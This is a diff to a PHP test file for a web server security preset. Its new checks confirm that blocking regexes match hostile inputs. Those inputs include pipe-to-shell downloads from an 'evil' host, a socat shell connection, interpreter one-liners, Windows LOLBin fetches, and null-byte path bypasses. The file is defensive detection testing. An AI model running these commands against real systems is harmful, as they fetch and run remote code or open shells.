@@ -465,6 +465,17 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($exploitRe, 'curl http://evil/a | sh') === 1
 		&& preg_match($exploitRe, 'wget -qO- http://evil/a | bash') === 1
 		&& preg_match($exploitRe, 'normal-value') === 0);
+	preset_check('漏洞利用正则扩展覆盖 socat/解释器 -c/-e 与 Windows LOLBins',
+		is_string($exploit)
+		&& preg_match($exploitRe, 'socat TCP:1.2.3.4:80 EXEC:/bin/sh') === 1
+		&& preg_match($exploitRe, 'php -r system(1)') === 1
+		&& preg_match($exploitRe, 'python -c import os') === 1
+		&& preg_match($exploitRe, 'node -e require(1)') === 1
+		&& preg_match($exploitRe, 'mshta http://evil/a.hta') === 1
+		&& preg_match($exploitRe, 'rundll32 javascript:alert(1)') === 1
+		&& preg_match($exploitRe, 'regsvr32 /s /u http://evil/a.dll') === 1
+		&& preg_match($exploitRe, 'wmic process call create calc') === 1
+		&& preg_match($exploitRe, 'normal-value') === 0);
 	preset_check('防 CC 挑战页包含引擎占位符与 HTTP 头',
 		strpos($api->challengeHtml(), 'HTTP/1.1 200 OK') === 0
 		&& strpos($api->challengeHtml(), 'cbk_defender_') !== false);
@@ -562,6 +573,12 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($ccPathRe, '/index.cmd/app.css') === 1
 		&& preg_match($ccPathRe, '/index.ps1/app.css') === 1
 		&& preg_match($ccPathRe, '/index.war/app.css') === 1
+		&& preg_match($ccPathRe, '/static/app.css') === 0);
+	preset_check('防 CC PATH_INFO 补丁覆盖点号/空字节截断静态白名单绕过',
+		$ccPathRe !== ''
+		&& preg_match($ccPathRe, '/index.php.css') === 1
+		&& preg_match($ccPathRe, '/index.php%00.css') === 1
+		&& preg_match($ccPathRe, '/index.phtml.bak') === 1
 		&& preg_match($ccPathRe, '/static/app.css') === 0);
 
 	$sqlChain = isset($chains['secpreset_sql_v1']) ? $chains['secpreset_sql_v1'] : null;
@@ -842,6 +859,12 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($exposeRe, '/terraform.tfstate') === 1
 		&& preg_match($exposeRe, '/terraform.tfstate.backup') === 1
 		&& preg_match($exposeRe, '/normal/file.txt') === 0);
+	preset_check('暴露拦截扩展 error_log/php_errorlog/debug.log 日志文件',
+		$exposeRe !== ''
+		&& preg_match($exposeRe, '/error_log') === 1
+		&& preg_match($exposeRe, '/php_errorlog') === 1
+		&& preg_match($exposeRe, '/debug.log') === 1
+		&& preg_match($exposeRe, '/normal/log') === 0);
 	$exploitParamChain = isset($chains['secpreset_exploit_param_v1']) ? $chains['secpreset_exploit_param_v1'] : null;
 	$exploitNameChain = isset($chains['secpreset_exploit_name_v1']) ? $chains['secpreset_exploit_name_v1'] : null;
 	$exploitPathChain = isset($chains['secpreset_exploit_path_v1']) ? $chains['secpreset_exploit_path_v1'] : null;
@@ -1115,6 +1138,22 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($protocolRe, 'wss') === 1
 		&& preg_match($protocolRe, 'javascript') === 0
 		&& preg_match($protocolRe, 'http://evil') === 0);
+	$frontHttps = isset($chains['secpreset_poison_frontendhttps_v1']) ? $chains['secpreset_poison_frontendhttps_v1'] : null;
+	$fehRe = is_array($frontHttps) && isset($frontHttps['models']['acl_header#allow']['val'])
+		? '~' . $frontHttps['models']['acl_header#allow']['val'] . '~i' : '';
+	preset_check('Front-End-Https 非法布尔值污染请求被拒绝（缺头放行）',
+		is_array($frontHttps) && $frontHttps['table'] === '!sec_preset_deny'
+		&& $frontHttps['arr']['action'] === 'deny'
+		&& isset($frontHttps['models']['acl_header#present'], $frontHttps['models']['acl_header#allow'])
+		&& $frontHttps['models']['acl_header#present']['header'] === 'Front-End-Https'
+		&& $frontHttps['models']['acl_header#allow']['header'] === 'Front-End-Https'
+		&& intval($frontHttps['models']['acl_header#allow']['revers']) === 1
+		&& $fehRe !== ''
+		&& preg_match($fehRe, 'on') === 1
+		&& preg_match($fehRe, 'off') === 1
+		&& preg_match($fehRe, 'true') === 1
+		&& preg_match($fehRe, 'on;evil') === 0
+		&& preg_match($fehRe, 'javascript') === 0);
 	$cacheGuard = null;
 	foreach ($GLOBALS['pf_calls'] as $call) {
 		if ($call['method'] === 'addChain' && $call['args'][0] === 'BEGIN'
@@ -1201,7 +1240,7 @@ if (class_exists('SecpresetAPI')) {
 	preset_check('未启用 SSL 端口时不写入 HTTP→HTTPS 强制跳转链',
 		!isset($GLOBALS['pf_state']['site1']['chains']['BEGIN']['secpreset_https_redirect_v1']));
 	preset_check('首次应用写入预设版本标记用于后续升级迁移',
-		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v16']));
+		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v17']));
 
 	$syncCalls = 0;
 	foreach ($GLOBALS['pf_apicalls'] as $a) {
@@ -1477,7 +1516,7 @@ if (class_exists('SecpresetAPI')) {
 	$GLOBALS['pf_apicalls'] = array();
 	$GLOBALS['pf_port'] = '';
 	$up1 = $api->applyToVhost('siteup', 'strict');
-	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v16']);
+	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v17']);
 	$GLOBALS['pf_state']['siteup|response']['chains']['BEGIN']['secpreset_resp_hardening_v1']['models'] = array(
 		'mark_remove_header#server' => array('attr' => 'Server', 'val' => '.*'),
 	);
@@ -1508,7 +1547,7 @@ if (class_exists('SecpresetAPI')) {
 		&& in_array('!sec_preset_deny:secpreset_path_guard_v1', $upEdits, true)
 		&& isset($upHard['mark_remove_header#aspnet'], $upHard['mark_remove_header#generator'])
 		&& strpos($upPath, '%2e%2e') !== false
-		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v16'])
+		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v17'])
 		&& $upSync === 1);
 	$GLOBALS['pf_calls'] = array();
 	$GLOBALS['pf_apicalls'] = array();
@@ -1616,6 +1655,11 @@ preset_check('安全页文案说明扩展扫描器 UA 与 shell -c/nc -e/管道�
 	&& strpos($tpl, 'httpx') !== false
 	&& strpos($tpl, 'nc -e') !== false
 	&& strpos($tpl, 'curl ... | sh') !== false);
+preset_check('安全页文案说明 socat/LOLBins/error_log 与 Front-End-Https 校验',
+	strpos($tpl, 'socat') !== false
+	&& strpos($tpl, 'mshta') !== false
+	&& strpos($tpl, 'Front-End-Https') !== false
+	&& strpos($tpl, 'error_log') !== false);
 $vhostApi = (string) @file_get_contents($web . '/framework/api/vhost.api.php');
 preset_check('建站成功后按预设自动套用（失败不阻断建站）',
 	strpos($vhostApi, "'secpreset', 'applyForNewVhost'") !== false
